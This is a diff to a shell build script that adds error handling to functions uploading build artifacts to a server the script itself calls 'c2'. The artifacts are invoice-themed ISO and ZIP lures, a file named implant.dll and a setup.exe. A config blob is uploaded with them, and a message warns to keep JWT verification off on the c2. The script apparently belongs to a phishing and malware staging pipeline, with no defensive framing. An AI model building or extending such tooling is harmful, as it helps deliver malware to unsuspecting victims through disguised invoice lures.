@@ -136,21 +136,36 @@ fi
 
 echo
 echo "uploading to $BASE"
+FAILED=0
 up() {
-  curl -fsS -X POST "$BASE/up" \
-    -H "apikey: $SUPABASE_KEY" -H "X-Drop-Key: $DROP_KEY" \
-    -F "machine=build" -F "stage=$2" -F "file=@$1" >/dev/null \
-    && echo "  ok   $1 -> $2" || echo "  FAIL $1 -> $2"
+  if curl -fsS -X POST "$BASE/up" \
+      -H "apikey: $SUPABASE_KEY" -H "X-Drop-Key: $DROP_KEY" \
+      -F "machine=build" -F "stage=$2" -F "file=@$1" >/dev/null; then
+    echo "  ok   $1 -> $2"
+  else
+    echo "  FAIL $1 -> $2"
+    FAILED=1
+  fi
 }
 up build/invoice.iso invoice.bin
 up build/Invoice_2026.zip invoice.zip
 up build/implant.dll p.bin
 up build/setup.exe setup.bin
 
-printf 'off=0\nhard=0\n' | curl -fsS -X POST "$BASE/up" \
-  -H "apikey: $SUPABASE_KEY" -H "X-Drop-Key: $DROP_KEY" \
-  -F "machine=build" -F "stage=cfg" -F "file=@-;filename=cfg" >/dev/null \
-  && echo "  ok   cfg"
+if printf 'off=0\nhard=0\n' | curl -fsS -X POST "$BASE/up" \
+    -H "apikey: $SUPABASE_KEY" -H "X-Drop-Key: $DROP_KEY" \
+    -F "machine=build" -F "stage=cfg" -F "file=@-;filename=cfg" >/dev/null; then
+  echo "  ok   cfg"
+else
+  echo "  FAIL cfg"
+  FAILED=1
+fi
+
+if [ "$FAILED" = "1" ]; then
+  echo
+  echo "!! one or more uploads failed - check that verify_jwt is OFF on c2"
+  exit 1
+fi
 
 echo
 echo "  pdf  $OUT"
